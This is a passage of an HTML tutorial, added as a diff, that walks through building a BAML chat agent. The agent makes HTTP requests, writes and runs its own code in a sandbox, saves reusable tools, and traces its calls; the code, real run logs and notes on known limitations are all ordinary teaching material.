+<p><code>F@spec(args)</code> gives you the call without running it: <code>.prompt()</code>, <code>.build_request()</code>, and <code>.parse(reply)</code>.</p>
+
+<h3 id="client"><span class="num">3.3</span>Configure the client</h3>
+<p>A client is an ordinary value that implements <code>ai.Client</code>. Swap the model by changing one constant.</p>
+<x-code file="baml_src/clients.baml">
+// Runs through your local `claude` CLI login: no API key needed.
+const Model = claude_code.ClaudeCodeClient.new(model = "sonnet");
+
+// Have an API key instead? Swap `Model` for one of these:
+//   const Model = anthropic.Client.new(model = "claude-sonnet-5-5"); // reads ANTHROPIC_API_KEY
+//   const Model = openai.ResponsesClient.new(model = "gpt-6-luna"); // reads OPENAI_API_KEY
+</x-code>
+<div class="call"><b>Key point</b><p>The <code>claude_code</code> client only accepts an object at the root of the output schema. Every AI function in this workshop returns a class for that reason.</p></div>
+
+<div class="check"><h4>Checkpoint: steps 1 and 2</h4><ul>
+  <li>A BAML HTTP server streams events to a browser.</li>
+  <li>An AI function returns a typed value, and you can see its prompt.</li>
+</ul></div>
+
+<h2 id="build-agent"><span class="num">4</span>Build the agent</h2>
+<h3 id="http-tool"><span class="num">4.1</span>Add an HTTP tool</h3>
+<p>Check out <code>step-3-tools</code>. The agent gets exactly one built-in tool, a general HTTP request. Everything else, such as Hacker News or PokeAPI, it builds from this.</p>
+<x-code file="baml_src/tools/http.baml">
+const MAX_BODY_CHARS = 20000;
+
+class HttpResult {
+    status: int,
+    body: string,
+}
+
+/// Sends an HTTP request and returns the status code and body, truncated to 20000 characters.
+function http_request(
+    url: string,
+    method: "GET" | "POST" | "PUT" | "PATCH" | "DELETE" = "GET",
+    headers: map<string, string> = {},
+    body: string = "",
+) -> HttpResult {
+    let req = baml.http.Request.from_url(url)
+        .set_method(method)
+        .set_headers(headers)
+        .set_body(body);
+    let resp = baml.http.send(req, timeout = baml.time.Duration.from_seconds(20));
+    HttpResult {
+        status: resp.status_code,
+        body: clip(resp.text(), MAX_BODY_CHARS),
+    }
+}
+</x-code>
+<p><code>clip</code> cuts the text to the limit and appends <code>[truncated: showing N of M characters]</code>. The <code>///</code> comment is the description the model sees.</p>
+<p>Add <code>tools:</code> to an AI function and calling it runs an agent: the model may call tools any number of times before it returns.</p>
+<x-code file="baml_src/chat_prompt.baml">
+function Chat(history: Message[]) -> Reply {
+    client: Model
+    tools: [http_request]
+    prompt: `
+        ${role("system")}
+        You are a friendly assistant. Get facts from public JSON APIs with http_request
+        instead of answering from memory.
+        Reply in GitHub-flavored Markdown. Link sources by title.
+        Keep answers short unless asked for detail.
+        ${for (let m in history)}
+        ${role(m.role)}
+        ${m.content}
+        ${endfor}
+        ${ctx.output_format()}
+    `
+}
+</x-code>
+<p>In <code>chat.baml</code>, <code>ai.Agent.new(client = Model, on_event = ...)</code> runs it and forwards each <code>ToolRequested</code> and <code>ToolCompleted</code> event to the UI.</p>
+<x-term title="step-3-tools: What are the top 3 stories on Hacker News right now?">
+tool_call   http_request {"url": "https://hacker-news.firebaseio.com/v0/topstories.json"}
+tool_result {"status":200,"body":"[50800677,50803268,50798828,50803387,..."}
+tool_call   http_request {"url": "https://hacker-news.firebaseio.com/v0/item/50800677.json"}
+tool_call   http_request {"url": "https://hacker-news.firebaseio.com/v0/item/50803268.json"}
+tool_call   http_request {"url": "https://hacker-news.firebaseio.com/v0/item/50798828.json"}
+tool_result {"status":200,"body":"{\"by\":\"acossta\",\"descendants\":103,\"id\":50800677,..."}
+tool_result {"status":200,"body":"{\"by\":\"wglb\",\"descendants\":39,\"id\":50803268,..."}
+tool_result {"status":200,"body":"{\"by\":\"susam\",\"descendants\":86,\"id\":50798828,..."}
+reply       Top 3 on Hacker News right now: ...
+</x-term>
+<p>The agent learned the Hacker News API from its training data, and ran the three item requests in parallel.</p>
+
+<h3 id="agent-loop"><span class="num">4.2</span>Write the agent loop</h3>
+<p>Check out <code>step-4-agent-loop</code>. An agent is a while loop: ask the model for the next action, run it, append the result to the history, and repeat until the model replies.</p>
+<p>The actions are a union. The union is the menu of tools:</p>
+<x-code file="baml_src/agent/agent_prompt.baml">
+class HttpRequest {
+    kind: "http_request",
+    method: "GET" | "POST" | "PUT" | "PATCH" | "DELETE",
+    url: string,
+    headers: map<string, string>,
+    body: string @description("Empty for GET"),
+}
+
+class Reply {
+    kind: "reply",
+    message: string @description("Markdown reply to the user. Ends the turn."),
+}
+
+type Action = HttpRequest | Reply;
+
+function NextStep(history: Turn[]) -> Step {
+    client: Model
+    prompt: `...`
+}
+</x-code>
+<x-code file="baml_src/agent/agent.baml">
+function run_agent(history: Turn[], emit: (UiEvent) -> void) -> void {
+    let step = 0;
+    while (step < MAX_STEPS) {
+        step += 1;
+        let action = NextStep(history).action;
+        history.push(ActionTurn { kind: "action", action: action });
+        if let reply: Reply = action {
+            emit(AssistantReply { kind: "reply", text: reply.message });
+            return;
+        }
+        if let req: HttpRequest = action {
+            let r = http_request(
+                req.url,
+                method = req.method,
+                headers = req.headers,
+                body = req.body,
+            );
+            history.push(ResultTurn {
+                kind: "result",
+                ok: true,
+                output: `HTTP ${r.status}\n${r.body}`,
+            });
+        }
+    }
+}
+</x-code>
+<p><code>Step</code> is a class with one field, <code>action: Action</code>, because the Claude Code client needs an object at the root. <code>Turn</code> is <code>UserTurn | ActionTurn | ResultTurn</code>.</p>
+<figure>
+<div class="diagram">
+<ol class="tape" id="tape">
+  <li class="u"><b>user</b><span>Compare pikachu and charizard: types and base stats.</span></li>
+  <li class="a"><b>action</b><span>http_request GET pokeapi.co/api/v2/pokemon/pikachu</span></li>
+  <li><b>result</b><span>HTTP 200 {"id":25,"name":"pikachu",... [truncated: showing 20000 of 350806 characters]</span></li>
+  <li class="a"><b>action</b><span>http_request POST beta.pokeapi.co/graphql/v1beta</span></li>
+  <li><b>result</b><span>HTTP 522 error code: 522</span></li>
+  <li class="a"><b>action</b><span>http_request POST beta.pokeapi.co/graphql/v1beta</span></li>
+  <li><b>result</b><span>HTTP 522 error code: 522</span></li>
+  <li class="a"><b>action</b><span>http_request GET play.pokemonshowdown.com/data/pokedex.json</span></li>
+  <li><b>result</b><span>HTTP 200 {"bulbasaur":{"num":1,... [truncated]</span></li>
+  <li class="f"><b>reply</b><span>## Pikachu vs. Charizard | | Pikachu | Charizard | ...</span></li>
+</ol>
+<div class="dbar"><span class="lbl">history: Turn[]</span><span class="sp"></span><button type="button" class="btn" data-play="tape">Play again</button></div>
+</div>
+<figcaption>The <code>history</code> array from a real step 4 run. Every model call reads all the turns above it. PokeAPI's 350 KB response doesn't fit, so the model looks for another source.</figcaption>
+</figure>
+
+<h3 id="code-mode"><span class="num">4.3</span>Let the model write code</h3>
+<p>Check out <code>step-5-code-mode</code>. Replace the HTTP action with one that carries a whole program:</p>
+<x-code file="baml_src/agent/agent_prompt.baml">
+class RunCode {
+    kind: "run_code",
+    why: string @description("One short sentence: what this code finds out"),
+    code: string @description("A complete BAML source file defining `function run() -> T`"),
+}
+
+type Action = RunCode | Reply;
+</x-code>
+<p>The program decodes only the fields it needs, fetches in parallel, and returns a small result. Same question, compared:</p>
+<figure>
+<div class="diagram">
+<div class="lanes" id="lanes">
+  <div class="panel">
+    <h4>Step 4: one request per model call</h4>
+    <div class="lane"><span class="lbl">model</span><div class="track"><i class="head"></i>
+      <span class="blk m" style="--s:0;--e:1">think</span><span class="blk m" style="--s:2;--e:3">think</span><span class="blk m" style="--s:4;--e:5">think</span><span class="blk m" style="--s:6;--e:7">think</span><span class="blk m" style="--s:8;--e:9">reply</span></div></div>
+    <div class="lane"><span class="lbl">network</span><div class="track"><i class="head"></i>
+      <span class="blk" style="--s:1;--e:2">GET</span><span class="blk err" style="--s:3;--e:4">522</span><span class="blk err" style="--s:5;--e:6">522</span><span class="blk" style="--s:7;--e:8">GET</span></div></div>
+    <p class="stat">5 model calls. 4 requests, one at a time: a 350 KB body cut to 20 KB, two server errors (dashed), then another source. Every raw body goes into the prompt.</p>
+  </div>
+  <div class="panel">
+    <h4>Step 5: one program</h4>
+    <div class="lane"><span class="lbl">model</span><div class="track"><i class="head"></i>
+      <span class="blk m" style="--s:0;--e:1">write</span><span class="blk m" style="--s:2;--e:3">reply</span></div></div>
+    <div class="lane"><span class="lbl">runtime</span><div class="track"><i class="head"></i>
+      <span class="blk" style="--s:1;--e:2">run()</span></div></div>
+    <div class="lane"><span class="lbl">network</span><div class="track"><i class="head"></i>
+      <span class="blk half" style="--s:1;--e:2">pikachu</span><span class="blk half2" style="--s:1;--e:2">charizard</span></div></div>
+    <p class="stat">2 model calls. 2 requests in parallel. Only the decoded stats go into the prompt.</p>
+  </div>
+</div>
+<div class="dbar"><button type="button" class="btn" data-play="lanes">Play again</button><button type="button" class="btn" data-skip="lanes">Skip</button></div>
+</div>
+<figcaption>Two real runs of "Compare pikachu and charizard". Each block is one step; widths are not measured times.</figcaption>
+</figure>
+<p>This is the program the model wrote in that run:</p>
+<x-code file="run.baml, written by the model (excerpt)">
+// Also declared: NamedRef, PokeType, Stat, StatRow, Summary.
+class Pokemon {
+    name: string,
+    types: PokeType[],
+    stats: Stat[],
+}
+
+function run() -> Summary[] {
+    let names = ["pikachu", "charizard"];
+    let futures = names.map((n) -> { spawn { baml.http.fetch(`https://pokeapi.co/api/v2/pokemon/${n}`).text() } });
+    let bodies: string[] = await baml.future.all(futures);
+    bodies.map((b) -> {
+        let p = baml.json.decode<Pokemon>(b);
+        let total = 0;
+        for (let s in p.stats) { total = total + s.base_stat; }
+        Summary {
+            name: p.name,
+            types: p.types.map((t) -> { t.type.name }),
+            stats: p.stats.map((s) -> { StatRow { name: s.stat.name, value: s.base_stat } }),
+            total: total,
+        }
+    })
+}
+</x-code>
+<p>To run it, <code>sandbox.baml</code> compiles the source with your program mounted as <code>host</code>, finds <code>run</code>, and calls it:</p>
+<x-code file="baml_src/agent/sandbox.baml">
+function compile_run(source: string) -> reflect.AnyFunction {
+    let pkg = reflect.Package.compile(
+        { "run.baml": source },
+        packages = { "host": reflect.Package.current() },
+    ) catch_all (e) {
+        let c: reflect.errors.CompilationError => throw CodeRejected {
+            reason: `compile error:\n${render_diagnostics(source, c)}`,
+        },
+        _ => throw CodeRejected { reason: `compile error: ${e}` },
+    };
+    pkg.find_function<reflect.AnyFunction>("root.run")
+        ?? throw CodeRejected { reason: "the code must define `function run() -> <any type>`" }
+}
+
+function run_code(source: string) -> string {
+    let run = compile_run(source);
+    let task = spawn { baml.json.stringify(reflect.call_any(run, {})) };
+    let watchdog = spawn {
+        baml.sys.sleep(baml.time.Duration.from_seconds(RUN_TIMEOUT_SECONDS));
+        task.cancel();
+    };
+    defer {
+        watchdog.cancel();
+    }
+    await task
+}
+</x-code>
+<p><code>reflect.Package.current()</code> is your running program. <code>reflect.call_any</code> calls a function value with named arguments in a map. <code>render_diagnostics</code> turns each compile diagnostic into a <code>run.baml:LINE: message</code> line.</p>
+<figure>
+<div class="diagram">
+<ol class="route" id="route-run">
+  <li><b>source</b><small>a string from the model</small></li>
+  <li><b>Package.compile</b><small>type-checks against <code>host</code></small></li>
+  <li><b>find_function</b><small>looks up <code>root.run</code></small></li>
+  <li><b>call_any</b><small>on its own green thread, with a watchdog</small></li>
+  <li><b>stringify</b><small>JSON back to the model</small></li>
+</ol>
+<div class="verdict" id="route-run-v">"[1,2,3]"</div>
+<div class="dbar">
+  <button type="button" class="btn" data-route="route-run" data-stop="5" data-msg='"[1,2,3]"' data-ok>valid code</button>
+  <button type="button" class="btn" data-route="route-run" data-stop="2" data-msg="compile error:&#10;run.baml:3: unresolved name: `missing_name`">compile error</button>
+  <button type="button" class="btn" data-route="route-run" data-stop="3" data-msg="the code must define `function run() -> <any type>`">no run()</button>
+  <button type="button" class="btn" data-route="route-run" data-stop="4" data-msg="panic: IndexOutOfBounds">panic</button>
+</div>
+</div>
+<figcaption>Where each kind of bad program stops. The messages are the real ones from <code>sandbox.baml</code>'s tests, and the model reads them and retries.</figcaption>
+</figure>
+<div class="call warn"><b>Caution</b><p>The watchdog cancels at the next <code>await</code> or I/O call. A tight loop with neither runs forever. Section 2.3 covers why real deployments need limits outside the language.</p></div>
+<div class="check"><h4>Checkpoint: steps 3 to 5</h4><ul>
+  <li><code>tools:</code> turns an AI function into an agent with no loop code.</li>
+  <li>Your own loop is a <code>while</code> over a union of actions.</li>
+  <li>In code mode, the model writes one program that fans out, and only the result comes back.</li>
+</ul></div>
+
+<h2 id="observe"><span class="num">5</span>Observe</h2>
+<h3 id="trace"><span class="num">5.1</span>Trace calls</h3>
+<p>Check out <code>step-6-observability</code>. AI functions record spans by default. To record a plain function too, add the trace directive:</p>
+<x-code file="baml_src/agent/sandbox.baml">
+// The directive records every call as a span: its source, result, and error.
+/// baml:$trace=trace.span
+function run_code(source: string) -> string {
+    ...
+}
+</x-code>
+<p>Label everything one chat turn records with the chat's id:</p>
+<x-code file="baml_src/chat.baml">
+let turn = trace.context(distinct_id = chat_id, metadata = { "message": message });
+run_agent(history, emit, $trace = turn.span(inputs = false));
+</x-code>
+<p>Set the project in <code>baml.toml</code>, then create it:</p>
+<x-code lang="toml" file="baml.toml">
+[boundary]
+project = "<your-org>/agent-workshop"
+</x-code>
+<x-term title="step-6-observability">
+$ baml cloud projects create agent-workshop --org <your-org>
+agent-workshop
+  Environments  production
+</x-term>
+
+<h3 id="query"><span class="num">5.2</span>Query spans</h3>
+<p><code>baml query</code> runs SQL over your spans in Boundary Cloud. Run <code>baml cloud recordings schema</code> to list the tables and columns.</p>
+<x-term title="step-6-observability">
+$ baml query "SELECT span_name, status, duration / 1e6 AS ms FROM spans WHERE span_name IN ('user.NextStep', 'user.run_code') ORDER BY start_time DESC LIMIT 4"
+note: querying Boundary Cloud; `baml local recordings query` queries this project's local recordings
+3 row(s)
+span_name      status           ms
+user.NextStep  return  4205.873504
+user.run_code  return   225.162208
+user.NextStep  return  5666.252785
+</x-term>
+<p><code>user.NextStep</code> is the model's choice; <code>user.run_code</code> is the program it wrote. Spans keep their inputs and outputs, so you can turn a failing run into a test.</p>
+
+<h3 id="dashboard"><span class="num">5.3</span>Build a dashboard</h3>
+<p>A Boundary Cloud dashboard is one HTML file. The page calls <code>boundary.query(sql)</code> for rows and <code>boundary.openSpan(id)</code> to open a span.</p>
+<x-code lang="js" file="dashboards/agent.html">
+const { rows } = await boundary.query(`
+    SELECT output_value['action']['kind'] AS action, count(*) AS n
+    FROM spans WHERE span_name = 'user.NextStep' AND status = 'return'
+    GROUP BY 1`);
+</x-code>
+<x-term title="step-6-observability">
+$ baml cloud dashboards create dashboards/agent.html --key agent --name "Agent activity"
+  ID        dsh_a62550dec30044ab99d9f2983d643e6f
+</x-term>
+<div class="call"><b>Tip</b><p>Ask your coding agent to write the dashboard. Give it the output of <code>baml cloud recordings schema</code> and the questions you want answered.</p></div>
+
+<h2 id="reflection"><span class="num">6</span>Reflection</h2>
+<h3 id="about-reflection"><span class="num">6.1</span>About reflection</h3>
+<p>Reflection lets a running program inspect itself: its functions, their signatures and docs, and its types. Like holding up a mirror, the program sees its own parts as values it can list, describe, and call.</p>
+<p>This agent uses it three ways:</p>
+<ul>
+  <li><b>Tool list in the UI.</b> Each tool's name, signature, and description come from <code>reflect.signature</code>.</li>
+  <li><b>API text in the prompt.</b> The model sees each tool as a BAML declaration.</li>
+  <li><b>Calls by name.</b> <code>reflect.call_any</code> calls a function value with a map of arguments.</li>
+</ul>
+<p>It also works for storage: a <code>reflect.AnyFunction</code> or a type's schema can be saved and loaded like any other data.</p>
+<p>Code mode is like <code>eval</code>: both run code that didn't exist when the program started. Reflection is the other half: it tells you what is there to call.</p>
+
+<h3 id="reflect-api"><span class="num">6.2</span>API reference</h3>
+<p>Select a call to see what it returns in this project. Outputs are from real runs of <code>step-8-persistence</code>.</p>
+<figure>
+<div class="play" id="play">
+  <div class="calls" role="group" aria-label="Reflection calls"></div>
+  <div class="pane"><p class="what"></p><pre class="expr"></pre><pre class="res"></pre></div>
+</div>
+</figure>
+<div class="scroll"><table>
+<thead><tr><th>API</th><th>Returns</th></tr></thead>
+<tbody>
+<tr><td><code>reflect.Package.current()</code></td><td>Your running program, as a <code>reflect.Package</code></td></tr>
+<tr><td><code>reflect.Package.compile(files, packages =)</code></td><td>A new package compiled from source strings</td></tr>
+<tr><td><code>pkg.functions()</code></td><td>Every function, by qualified name</td></tr>
+<tr><td><code>pkg.find_function&lt;T&gt;(name)</code></td><td>The function as <code>T</code>, or <code>null</code></td></tr>
+<tr><td><code>pkg.get_function&lt;T&gt;(name)</code></td><td>The function as <code>T</code>; throws if missing</td></tr>
+<tr><td><code>pkg.globals()</code></td><td>Every top-level <code>const</code>, by name</td></tr>
+<tr><td><code>reflect.signature(f)</code></td><td><code>name</code>, <code>args</code>, <code>opts</code>, <code>returns</code>, <code>docstring</code></td></tr>
+<tr><td><code>reflect.call_any(f, args)</code></td><td>The result of calling <code>f</code> with named arguments</td></tr>
+<tr><td><code>reflect.Type.of&lt;T&gt;()</code></td><td>A type you can inspect, for example <code>.as_class()?.fields()</code></td></tr>
+</tbody></table></div>
+
+<h3 id="reflection-try"><span class="num">6.3</span>Try it</h3>
+<p>The tool catalog builds each tool's signature line from its <code>reflect.Signature</code>. Optional parameters, the ones with defaults, are in <code>opts</code>.</p>
+<x-code file="baml_src/tools/catalog.baml">
+function signature_line(sig: reflect.Signature) -> string {
+    let params = sig.args.map((a) -> { `${a.name}: ${a.type}` });
+    let optional = sig.opts.values().collect().map((a) -> {
+        `${a.name}: ${a.type} = ...`
+    });
+    `${sig.name ?? "?"}(${params.concat(optional).join(", ")}) -> ${sig.returns}`
+}
+</x-code>
+<x-term title="step-7-dynamic-tools">
+$ baml run -e 'describe_function(http_request)'
+"http_request(url: string, method: \"GET\" | \"POST\" | \"PUT\" | \"PATCH\" | \"DELETE\" = ..., headers: map<string, string> = ..., body: string = ...) -> HttpResult\n  Sends an HTTP request and returns the status code and body, truncated to 20000 characters. ..."
+$ baml run -e 'reflect.Type.of<HttpResult>().to_baml()'
+"class HttpResult {\n  status int\n  body string\n}"
+</x-term>
+
+<h2 id="save-tools"><span class="num">7</span>Save and reuse tools</h2>
+<h3 id="tools-how"><span class="num">7.1</span>How it works</h3>
+<p>Check out <code>step-7-dynamic-tools</code>. A saved tool is one BAML file in <code>agent_tools/</code>, named after its function. The agent gets a third action:</p>
+<x-code file="baml_src/agent/agent_prompt.baml">
+class CreateTool {
+    kind: "create_tool",
+    name: string @description("snake_case; the function's name and the file's name"),
+    code: string @description("A complete BAML source file: a /// doc comment, then `function <name>(...) -> T`"),
+}
+
+type Action = RunCode | CreateTool | Reply;
+</x-code>
+<div class="scroll"><table>
+<thead><tr><th>Operation</th><th>How</th></tr></thead>
+<tbody>
+<tr><td>Create or update</td><td>The <code>create_tool</code> action. Saving a name again replaces the file.</td></tr>
+<tr><td>Read</td><td><code>GET /api/tools</code> lists built-in and saved tools, using reflection.</td></tr>
+<tr><td>Delete</td><td><code>DELETE /api/tools/&lt;name&gt;</code>, or the delete button in the UI.</td></tr>
+</tbody></table></div>
+<p>All saved tools compile together into one package. The sandbox mounts it as <code>tools</code>, next to <code>host</code>, so model code calls <code>tools.hn_top_stories(5)</code>. Tools can call each other by bare name.</p>
+
+<h3 id="validate-save"><span class="num">7.2</span>Validate and save</h3>
+<p><code>Toolbox</code> in <code>baml_src/agent/toolbox.baml</code> holds the tools' sources and their compiled package:</p>
+<x-code file="baml_src/agent/toolbox.baml">
+class Toolbox {
+    // Tool name -> BAML source.
+    sources: map<string, string>,
+    package: reflect.Package,
+
+    // Compiles every tool into one package, with your program mounted as `host`.
+    function compile(sources: map<string, string>) -> Toolbox {
+        let files: map<string, string> = {};
+        for (let (let name, let source) in sources.entries()) {
+            files.set(`${name}.baml`, source);
+        }
+        let package = reflect.Package.compile(files, packages = { "host": reflect.Package.current() });
+        Toolbox { sources: sources, package: package }
+    }
+}
+</x-code>
+<p><code>Toolbox.load()</code> reads every file in <code>agent_tools/</code> and calls <code>compile</code>. <code>save</code> checks a new tool before it writes anything:</p>
+<figure>
+<div class="diagram">
+<ol class="route" id="route-save">
+  <li><b>name</b><small>a snake_case identifier</small></li>
+  <li><b>compile</b><small>with every saved tool</small></li>
+  <li><b>entry point</b><small>a function named after the file</small></li>
+  <li><b>doc comment</b><small>becomes the description</small></li>
+  <li><b>write</b><small><code>agent_tools/&lt;name&gt;.baml</code></small></li>
+  <li><b>reload</b><small>callable as <code>tools.&lt;name&gt;</code> next step</small></li>
+</ol>
+<div class="verdict" id="route-save-v">saved hn_top_stories(limit: int) -&gt; HnStory[]</div>
+<div class="dbar">
+  <button type="button" class="btn" data-route="route-save" data-stop="6" data-msg="saved hn_top_stories(limit: int) -> HnStory[]" data-ok>valid tool</button>
+  <button type="button" class="btn" data-route="route-save" data-stop="1" data-msg='tool not saved: tool names are snake_case identifiers, got "Top-Stories"'>bad name</button>
+  <button type="button" class="btn" data-route="route-save" data-stop="2" data-msg="tool not saved: compile error:&#10;pokemon.baml:44: type `string` has no member `lower`">compile error</button>
+  <button type="button" class="btn" data-route="route-save" data-stop="4" data-msg="tool not saved: add a /// doc comment above function hn_top_stories: it is the tool's description">no doc comment</button>
+</div>
+</div>
+<figcaption>The checks in <code>Toolbox.save</code>. The compile error and missing doc comment are from the agent's first attempts in a real run; it fixed both and saved.</figcaption>
+</figure>
+<x-code file="baml_src/agent/toolbox.baml">
+function save(self, name: string, code: string) -> Toolbox {
+    if (!baml.regex.new(`^[a-z][a-z0-9_]*$`).has_match(name)) {
+        throw InvalidTool { reason: `tool names are snake_case identifiers, got "${name}"` };
+    }
+    let candidate = Toolbox.compile({ ...self.sources, name: code });
+    let entry = candidate.package.find_function<reflect.AnyFunction>(`root.${name}`)
+        ?? throw InvalidTool { reason: `the code must define a function named ${name}` };
+    if (!reflect.signature(entry).docstring) {
+        throw InvalidTool { reason: `add a /// doc comment above function ${name}: it is the tool's description` };
+    }
+    baml.fs.mkdir(TOOLS_DIR, baml.fs.MkdirOptions { recursive: true });
+    baml.fs.write(`${TOOLS_DIR}/${name}.baml`, code);
+    candidate
+}
+</x-code>
+<p>The sandbox mounts the saved tools only when it gets them:</p>
+<x-code file="baml_src/agent/sandbox.baml">
+function sandbox_packages(tools: reflect.Package?) -> map<string, reflect.Package> {
+    let packages: map<string, reflect.Package> = { "host": reflect.Package.current() };
+    if let saved: reflect.Package = tools {
+        packages.set("tools", saved);
+    }
+    packages
+}
+</x-code>
+
+<h3 id="exercise"><span class="num">7.3</span>Exercise: rebuild the HN and Pok&eacute;mon tools</h3>
+<p>The agent starts with only <code>http_request</code>. Have it build the Hacker News and Pok&eacute;mon tools itself.</p>
+<ol class="steps">
+  <li>Run <code>baml run main</code> and open a new chat.</li>
+  <li>Send this message:
+    <x-code lang="text">
+    Save a tool named hn_top_stories(limit: int) that returns the top Hacker News stories with title, url, points and comment count. Then save a tool named pokemon(name: string) that returns a pokemon's types, abilities and base stats. Try both.
+    </x-code></li>
+  <li>Watch the <b>Tools</b> panel. Both tools appear when they are saved.</li>
+  <li>Open a second chat and ask for the top 5 stories. The agent calls <code>tools.hn_top_stories(5)</code> instead of the raw API.</li>
+</ol>
+<x-term title="step-7-dynamic-tools">
+create_tool  hn_top_stories   saved hn_top_stories(limit: int) -> HnStory[]
+create_tool  pokemon          tool not saved: compile error:
+                              pokemon.baml:44: type `string` has no member `lower`
+create_tool  pokemon          saved pokemon(name: string) -> Pokemon
+run_code     Try both saved tools: top 5 HN stories and pikachu's data.
+reply        I saved both tools and ran each one successfully.
+</x-term>
+<p>More to try:</p>
+<ul>
+  <li>Make yourself a tool that gets the current weather for any city (open-meteo, no key needed).</li>
+  <li>Make a fake <code>send_email</code> tool that appends to <code>.data/outbox.jsonl</code>, then email my team today's top HN story.</li>
+  <li>Add a tool that looks up a Rust crate on crates.io, then compare serde and tokio.</li>
+  <li>Add a tool that searches the web with Exa. Set <code>EXA_API_KEY</code> before <code>baml run main</code>.</li>
+</ul>
+<div class="check"><h4>Checkpoint: steps 6 and 7</h4><ul>
+  <li>Every model call and every program run is a span you can query.</li>
+  <li>Reflection lists tools and describes them to the model.</li>
+  <li>The agent writes, checks, saves, and reuses its own tools.</li>
+</ul></div>
+
+<h2 id="persist"><span class="num">8</span>Persist conversations</h2>
+<p>Check out <code>step-8-persistence</code>. Each chat is one JSON file in <code>.data/chats/</code>. A turn loads the chat, runs the agent, and saves on every way out:</p>
+<x-code file="baml_src/chat.baml">
+function respond(chat_id: string, message: string, emit: (UiEvent) -> void) -> void {
+    let chat = STORE.load_or_new(chat_id, message);
+    // Save on every way out of this turn: reply, error, or panic.
+    defer {
+        STORE.save(chat);
+    }
+    chat.turns.push(UserTurn { kind: "user", text: message });
+    let turn = trace.context(distinct_id = chat_id, metadata = { "message": message });
+    run_agent(chat.turns, emit, $trace = turn.span(inputs = false));
+}
+</x-code>
+<p><code>STORE</code> is a <code>ChatStore</code> in <code>baml_src/chats.baml</code>. It encodes a <code>Conversation</code> with <code>baml.json.stringify</code> and writes it with <code>baml.fs.write_atomic</code>, so a crash never leaves half a file. Loading decodes the same class with <code>baml.json.decode&lt;Conversation&gt;</code>.</p>
+<x-code file="baml_src/chats.baml">
+function path(self, id: string) -> string {
+    // Ids come from the browser: letters, digits, dashes, so they can't escape the folder.
+    if (!baml.regex.new(`^[A-Za-z0-9-]{1,64}$`).has_match(id)) {
+        throw BadChatId { id: id };
+    }
+    `${self.dir}/${id}.json`
+}
+</x-code>
+<p>To check it:</p>
+<ol class="steps">
+  <li>Send a message, then stop the server with Ctrl+C.</li>
+  <li>Run <code>baml run main</code> again and reload the page.</li>
+  <li>Open the chat from the sidebar. Its messages, code, and results replay from the saved turns.</li>
+</ol>
+<x-term title="step-8-persistence">
+# after one message, stop the server and start it again
+$ baml run main
+[INFO] Listening on http://127.0.0.1:4321
+$ ls .data/chats
+persist-demo.json
+$ curl -s localhost:4321/api/chats
+[{"id":"persist-demo","title":"What are the top 3 stories on Hacker News right now?","updated_at":"2026-12-08T04:28:21.305638Z"}]
+</x-term>
+
+<h2 id="summary"><span class="num">9</span>Summary</h2>
+<h3 id="architecture"><span class="num">9.1</span>Architecture</h3>
+<p>You built a chat agent in one BAML program. It starts with one HTTP tool, writes code to answer questions, and saves the code worth keeping as tools.</p>
+<div class="scroll"><table>
+<thead><tr><th>File</th><th>What it holds</th></tr></thead>
+<tbody>
+<tr><td><code>baml_src/server/server.baml</code></td><td>HTTP routes: the page, <code>/api/chat</code>, tools, chats</td></tr>
+<tr><td><code>baml_src/agent/agent.baml</code></td><td>The agent loop and the conversation types</td></tr>
+<tr><td><code>baml_src/agent/agent_prompt.baml</code></td><td><code>NextStep</code>, the AI function that picks each action</td></tr>
+<tr><td><code>baml_src/agent/sandbox.baml</code></td><td>Compiles and runs the model's code</td></tr>
+<tr><td><code>baml_src/agent/toolbox.baml</code></td><td>Saved tools: load, validate, save, delete</td></tr>
+<tr><td><code>baml_src/tools/http.baml</code></td><td><code>http_request</code>, the one built-in tool</td></tr>
+<tr><td><code>baml_src/tools/catalog.baml</code></td><td>Tool listings, built with reflection</td></tr>
+<tr><td><code>baml_src/chats.baml</code></td><td>Saved conversations</td></tr>
+<tr><td><code>web/index.html</code></td><td>The whole UI, one file</td></tr>
+<tr><td><code>dashboards/agent.html</code></td><td>The Boundary Cloud dashboard</td></tr>
+</tbody></table></div>
+
+<h3 id="known-issues"><span class="num">9.2</span>Known issues</h3>
+<p>These apply to toolchain 0.27.0. The workshop code works around each one.</p>
+<div class="scroll"><table>
+<thead><tr><th>Issue</th><th>Workaround</th></tr></thead>
+<tbody>
+<tr><td>The <code>claude_code</code> client fails when the output schema's root is not an object. The error is "the Claude Code CLI exited with code 1".</td><td>Return a class. <code>NextStep</code> returns <code>Step { action }</code>.</td></tr>
+<tr><td><code>await baml.future.all(xs.map(...spawn...))</code> loses its element type (E0155).</td><td>Annotate: <code>let bodies: string[] = await baml.future.all(futures);</code></td></tr>
+<tr><td>Cancellation is cooperative. A loop with no <code>await</code> or I/O ignores the watchdog.</td><td>None in-language. Limit CPU time outside the process.</td></tr>
+<tr><td>Compiled code has every capability the server has.</td><td>See section 2.3.</td></tr>
+</tbody></table></div>
+</main>
+</div>
+
+<script>
+{
+const reduce = matchMedia("(prefers-reduced-motion: reduce)").matches;
+const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
+
+/* contents rail: scroll spy, progress, phone toggle */
+const side = document.getElementById("side");
+const mbar = document.getElementById("mbar");
+const mcur = document.getElementById("mcur");
+const meter = document.getElementById("meter");
+const links = [...document.querySelectorAll(".toc a")];
+const heads = links.map((a) => document.getElementById(a.dataset.id)).filter(Boolean);
+mbar.addEventListener("click", () => {
+  const open = side.classList.toggle("open");
+  mbar.setAttribute("aria-expanded", String(open));
+});
+links.forEach((a) => a.addEventListener("click", () => {
+  side.classList.remove("open");
+  mbar.setAttribute("aria-expanded", "false");
+}));
+let ticking = false;
+function spy() {
+  ticking = false;
+  const y = 140;
+  let cur = 0;
+  heads.forEach((h, i) => { if (h.getBoundingClientRect().top < y) cur = i; });
+  links.forEach((a, i) => {
+    a.classList.toggle("active", i === cur);
+    a.classList.toggle("done", i < cur);
+  });
+  document.querySelectorAll(".toc > li").forEach((li) => li.classList.toggle("open", li.contains(links[cur])));
+  const a = links[cur];
+  mcur.innerHTML = "";
+  const n = document.createElement("span");
+  n.textContent = a.querySelector(".tn").textContent;
+  mcur.append(n, document.createTextNode(a.textContent.slice(n.textContent.length)));
+  const doc = document.documentElement;
+  const p = doc.scrollTop / Math.max(1, doc.scrollHeight - doc.clientHeight);
+  meter.style.width = (Math.min(1, p) * 100).toFixed(1) + "%";
+}
